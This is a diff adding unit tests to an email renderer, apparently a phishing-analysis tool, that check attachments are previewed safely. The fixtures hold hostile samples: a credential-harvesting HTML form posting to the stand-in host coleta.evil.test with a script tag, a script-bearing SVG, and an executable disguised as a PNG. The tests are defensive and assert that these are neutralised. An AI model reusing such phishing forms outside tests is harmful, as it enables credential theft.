@@ -33,6 +33,7 @@ Run with:  python -m unittest test_email_render   (from the app/ directory)
 
 import hashlib
 import unittest
+import unittest.mock
 
 import requests
 
@@ -291,6 +292,136 @@ class AttachmentsAreDescribedNotReturned(unittest.TestCase):
 		entry = payload['attachments'][0]
 		self.assertEqual(entry['declaredType'], 'application/pdf')
 		self.assertNotEqual(entry['realType'], 'application/pdf')
+
+
+PNG_1PX = bytes.fromhex(
+	'89504e470d0a1a0a0000000d4948445200000001000000010806000000'
+	'1f15c4890000000d49444154789c6360000002000154a24f5d0000000049454e44ae426082')
+
+
+def multipart_with(parts, html = '<p>veja o anexo</p>'):
+	"""A multipart/mixed message: an HTML body plus `parts`, each (headers, bytes)."""
+	import base64
+	out = (
+		'From: a@b.test\r\n'
+		'Subject: com anexo\r\n'
+		'MIME-Version: 1.0\r\n'
+		'Content-Type: multipart/mixed; boundary="B"\r\n'
+		'\r\n'
+	)
+	if html is not None:
+		out += '--B\r\nContent-Type: text/html; charset=utf-8\r\n\r\n' + html + '\r\n'
+	for headers, content in parts:
+		out += '--B\r\n' + headers + 'Content-Transfer-Encoding: base64\r\n\r\n'
+		out += base64.b64encode(content).decode('ascii') + '\r\n'
+	return (out + '--B--\r\n').encode('utf-8')
+
+
+@unittest.skipIf(email_render is None, 'python-magic is not installed outside the image')
+class AttachmentsCanBeSeen(unittest.TestCase):
+	"""What an analyst could not see before: an attached image, page or text."""
+
+	def test_an_image_attached_from_gmail_is_listed_and_shown(self):
+		# Gmail stamps a Content-ID on every attachment. That used to make the
+		# photo an "inline" letterhead the body never drew: on no screen at all
+		raw = multipart_with([(
+			'Content-Type: image/png; name="comprovante.png"\r\n'
+			'Content-Disposition: attachment; filename="comprovante.png"\r\n'
+			'Content-ID: <f_mabc123>\r\nX-Attachment-Id: f_mabc123\r\n', PNG_1PX)])
+		payload = email_render.render(raw, fetch_remote = False)
+		self.assertEqual([a['name'] for a in payload['attachments']], ['comprovante.png'])
+		entry = payload['attachments'][0]
+		self.assertEqual(entry['sha256'], hashlib.sha256(PNG_1PX).hexdigest())
+		self.assertEqual(entry['preview']['kind'], 'image')
+		self.assertTrue(entry['preview']['src'].startswith('data:image/png;base64,'))
+		self.assertEqual(payload['inlineCount'], 0)
+
+	def test_an_inline_image_nobody_draws_is_listed(self):
+		raw = multipart_with([(
+			'Content-Type: image/png\r\nContent-Disposition: inline; filename="IMG_0001.png"\r\n'
+			'Content-ID: <img1>\r\n', PNG_1PX)], html = None)
+		payload = email_render.render(raw, fetch_remote = False)
+		self.assertEqual(len(payload['attachments']), 1)
+		self.assertEqual(payload['attachments'][0]['preview']['kind'], 'image')
+
+	def test_an_image_the_body_draws_stays_in_the_body_only(self):
+		raw = multipart_with([(
+			'Content-Type: image/png\r\nContent-ID: <logo>\r\n', PNG_1PX)], html = '<img src="cid:logo">')
+		payload = email_render.render(raw, fetch_remote = False)
+		self.assertIn('data:image/png;base64,', payload['html'])
+		self.assertEqual(payload['attachments'], [])
+		self.assertEqual(payload['inlineCount'], 1)
+
+	def test_an_attached_page_is_laid_out_inert_with_its_form_described(self):
+		page = (
+			'<html><head><script>steal()</script></head><body>'
+			'<h1>Acesse sua conta</h1>'
+			'<form action="https://coleta.evil.test/post.php" method="post">'
+			'<input type="email" name="login" placeholder="seu e-mail">'
+			'<input type="password" name="senha">'
+			'<input type="hidden" name="alvo" value="vitima@empresa.test">'
+			'<button type="submit" onclick="x()">Entrar</button>'
+			'</form><a href="javascript:alert(1)">ajuda</a></body></html>'
+		).encode('utf-8')
+		raw = multipart_with([(
+			'Content-Type: text/html; name="fatura.html"\r\n'
+			'Content-Disposition: attachment; filename="fatura.html"\r\n', page)])
+		entry = email_render.render(raw, fetch_remote = False)['attachments'][0]
+		preview = entry['preview']
+		self.assertEqual(preview['kind'], 'html')
+		html = preview['html'].lower()
+		# `javascript:` may still be *printed* — as the blocked destination in
+		# data-url, like any link of the body — but never as something to follow
+		for gone in ('<script', 'steal(', '<form', '<input', '<button', 'onclick', 'href='):
+			self.assertNotIn(gone, html)
+		self.assertIn('(esquema bloqueado) javascript:', html)
+		self.assertIn('acesse sua conta', html)
+		self.assertIn('campo de senha', html)
+		self.assertIn('entrar', html)
+		self.assertIn('vitima@empresa.test', html)
+		self.assertEqual(preview['formActions'], ['https://coleta.evil.test/post.php'])
+		self.assertEqual(preview['scripts'], 1)
+
+	def test_a_page_never_fetches_its_remote_images(self):
+		page = b'<p>oi</p><img src="https://cdn.evil.test/logo.png">'
+		raw = multipart_with([(
+			'Content-Type: text/html\r\nContent-Disposition: attachment; filename="a.htm"\r\n', page)])
+		with unittest.mock.patch.object(email_render.RemoteImageFetcher, 'fetch') as fetch:
+			entry = email_render.render(raw, fetch_remote = True)['attachments'][0]
+		fetch.assert_not_called()
+		self.assertEqual(entry['preview']['blockedCount'], 1)
+		self.assertNotIn('cdn.evil.test/logo.png"', entry['preview']['html'])
+
+	def test_an_svg_is_never_shown(self):
+		svg = b'<svg xmlns="http://www.w3.org/2000/svg"><script>alert(1)</script></svg>'
+		raw = multipart_with([(
+			'Content-Type: image/svg+xml\r\nContent-Disposition: attachment; filename="logo.svg"\r\n', svg)])
+		entry = email_render.render(raw, fetch_remote = False)['attachments'][0]
+		self.assertNotIn('preview', entry)
+
+	def test_an_executable_named_like_an_image_is_not_shown(self):
+		exe = b'MZ\x90\x00' + b'\x00' * 200
+		raw = multipart_with([(
+			'Content-Type: image/png\r\nContent-Disposition: attachment; filename="foto.png"\r\n', exe)])
+		entry = email_render.render(raw, fetch_remote = False)['attachments'][0]
+		self.assertNotIn('preview', entry)
+		self.assertNotEqual(entry['realType'], 'image/png')
+
+	def test_a_text_file_is_shown_as_text(self):
+		raw = multipart_with([(
+			'Content-Type: text/plain; charset=utf-8\r\n'
+			'Content-Disposition: attachment; filename="instrucoes.txt"\r\n',
+			'Pague o boleto até sexta.'.encode('utf-8'))])
+		entry = email_render.render(raw, fetch_remote = False)['attachments'][0]
+		self.assertEqual(entry['preview'], {'kind': 'text', 'text': 'Pague o boleto até sexta.', 'truncated': False})
+
+	def test_an_image_over_the_view_ceiling_says_why(self):
+		big = PNG_1PX + b'\x00' * (email_render.MAX_PREVIEW_IMAGE_BYTES + 1)
+		raw = multipart_with([(
+			'Content-Type: image/png\r\nContent-Disposition: attachment; filename="grande.png"\r\n', big)])
+		entry = email_render.render(raw, fetch_remote = False)['attachments'][0]
+		self.assertNotIn('preview', entry)
+		self.assertIn('não exibida', entry['previewSkipped'])
 
 
 @unittest.skipIf(email_render is None, 'python-magic is not installed outside the image')
